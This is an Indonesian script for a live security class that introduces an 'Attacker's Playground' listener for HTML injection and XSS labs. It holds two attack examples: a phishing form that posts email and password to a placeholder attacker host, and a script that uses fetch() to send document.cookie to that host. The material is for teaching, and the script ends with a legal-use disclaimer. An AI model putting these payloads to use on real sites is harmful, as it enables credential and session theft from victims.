@@ -1,0 +1,140 @@
+NASKAH LIVE CLASS: ATTACKER'S PLAYGROUND
+==========================================
+(Naskah buat dibacain langsung, gaya ngobrol santai. Bagian dalam kurung
+siku [ ] itu instruksi buat kamu sendiri, bukan buat dibaca.)
+
+
+[BAGIAN 1 - PEMBUKA]
+---------------------
+
+Oke, sebelum kita masuk ke lab-lab HTML Injection sama XSS, saya mau
+kenalin dulu satu tools kecil yang bakal kita pakai berkali-kali ke
+depannya. Namanya "Attacker's Playground".
+
+Gampangnya gini... kalau kita jadi attacker, terus kita berhasil bikin
+korban ngirim data ke kita — entah itu password yang diketik korban,
+atau cookie login korban — data itu kan harus nyampe ke suatu tempat.
+Nah, tempat itu yang kita sebut Attacker's Playground.
+
+Anggep aja ini kayak kotak surat kosong yang kita punya sendiri. Terus
+kita sebar link jebakan ke orang lain. Begitu ada yang kena, suratnya
+otomatis masuk ke kotak surat kita, dan kita bisa baca isinya.
+
+[JEDA. Tunjuk ke layar]
+
+Coba kalian lihat sidebar di kiri, ada tombol hijau tulisannya
+"Attacker's Playground". Klik itu.
+
+[Klik tombol, tunggu tab baru kebuka]
+
+Nah ini dia. Kelihatan kan, ada dashboard item-hijau kayak gini. Judulnya
+"listener logs". Sekarang masih kosong, tulisannya "No hits yet" —
+karena kita belum ngirim apa-apa ke sini. Nanti begitu ada yang masuk,
+langsung muncul baris baru di paling atas. Halaman ini refresh otomatis
+tiap 2 detik, jadi kita gak perlu klik refresh manual.
+
+
+[BAGIAN 2 - KENAPA INI DIPAKE DI BANYAK LAB]
+----------------------------------------------
+
+Nah, kenapa saya kenalin ini sebelum masuk lab? Karena tools ini bakal
+kepake berulang-ulang, di lab yang beda-beda, dengan pola yang sama:
+"kirim data korban keluar, ke tempat yang kita kontrol".
+
+Di lab HTML Injection, nanti kita pakai buat bikin form phishing palsu.
+Di lab XSS, nanti kita pakai buat nyolong cookie. Konsepnya sama persis,
+cuma cara ngirimnya beda. Nah biar kalian gak bingung berkali-kali, kita
+bahas tuntas sekali di sini.
+
+
+[BAGIAN 3 - CONTOH DI LAB HTML INJECTION]
+--------------------------------------------
+
+Oke, sekarang bayangin kita lagi di lab HTML Injection. Di lab itu, ada
+kolom input — misalnya kolom ulasan produk — yang gak nyaring input
+kita dengan baik. Apapun yang kita ketik, langsung ditampilin apa
+adanya ke pengguna lain.
+
+Nah, karena bisa nyuntik HTML bebas, kita bisa bikin FORM LOGIN PALSU.
+Coba perhatiin kode ini:
+
+    <form action="http://ALAMAT-PLAYGROUND-KITA/">
+      <input name="email" placeholder="Email">
+      <input name="password" type="password" placeholder="Password">
+      <button type="submit">Login</button>
+    </form>
+
+[JEDA. Jelasin pelan-pelan]
+
+Yang penting di sini itu bagian "action". Itu nentuin ke mana data form
+ini bakal dikirim pas tombol submit diklik. Normalnya, form beneran itu
+action-nya ngarah ke server aplikasi asli. Tapi di sini, kita ganti jadi
+alamat Attacker's Playground kita.
+
+Jadi kebayang skenarionya: korban buka halaman ulasan produk, dia lihat
+ada form yang keliatannya kayak "login ulang" — padahal itu suntikan
+kita. Korban gak curiga, dia ngetik email sama password-nya, terus klik
+Login.
+
+[Klik submit di depan kelas, kalau ada demo live]
+
+Nah, coba kita balik ke tab dashboard tadi... ini dia, muncul baris
+baru. Kalau kita buka, kelihatan di bagian "Body" — email sama password
+yang tadi diketik, kekirim persis ke sini. Itulah kenapa form phishing
+ini berbahaya banget kalau kejadian di dunia nyata.
+
+
+[BAGIAN 4 - CONTOH DI LAB XSS]
+---------------------------------
+
+Sekarang, beda cerita kalau kita di lab XSS. Di HTML Injection tadi kita
+cuma bisa nyuntik tag HTML doang, gak bisa jalanin JavaScript. Tapi di
+lab XSS, kita bisa nyuntik SCRIPT beneran yang jalan di browser korban.
+
+Salah satu serangan XSS paling klasik itu nyolong cookie. Cookie itu
+kayak "kartu bukti udah login" yang disimpen browser. Kalau cookie ini
+berhasil dicuri, attacker bisa pura-pura jadi korban, tanpa perlu tau
+password sama sekali.
+
+Contoh kodenya kayak gini:
+
+    <script>
+      fetch('http://ALAMAT-PLAYGROUND-KITA/?msg=' + document.cookie)
+    </script>
+
+[JEDA. Jelasin]
+
+"document.cookie" itu cara JavaScript buat baca cookie yang lagi aktif
+di browser. Terus kita tempel ke belakang URL playground kita, dan kita
+"fetch" — alias kita kirim request ke sana.
+
+Begitu script ini kejalanin di browser korban, cookie-nya otomatis
+"ditembak" ke playground kita. Kita tinggal buka dashboard logs, terus
+lihat bagian "Query Params" atau "URL" — di situ keliatan cookie korban,
+lengkap.
+
+[Kalau demo live, tunjukin hasilnya di dashboard]
+
+Ini juga yang bikin XSS dianggap lebih parah dibanding HTML Injection
+biasa — karena kita bisa jalanin logic JavaScript, bukan cuma nampilin
+markup doang.
+
+
+[BAGIAN 5 - PENUTUP / DISCLAIMER]
+------------------------------------
+
+Sebelum kita lanjut praktek, saya mau tekenin satu hal penting.
+
+Semua yang kita pelajarin di sini — form phishing, curi cookie — itu
+teknik yang beneran dipakai di serangan nyata. Kita belajar ini BUKAN
+biar bisa jahilin orang, tapi biar kita ngerti cara kerjanya, jadi nanti
+kalau kita jadi developer atau security engineer, kita tau celah kayak
+gini harus ditutup gimana.
+
+Jadi aturan mainnya simpel: semua eksperimen cuma di lab ini, di
+environment kita sendiri. Jangan pernah coba pola yang sama ke web orang
+lain tanpa izin resmi — itu ranahnya ilegal.
+
+Oke, ada pertanyaan dulu sebelum kita lanjut ke lab pertama?
+
+[SELESAI]
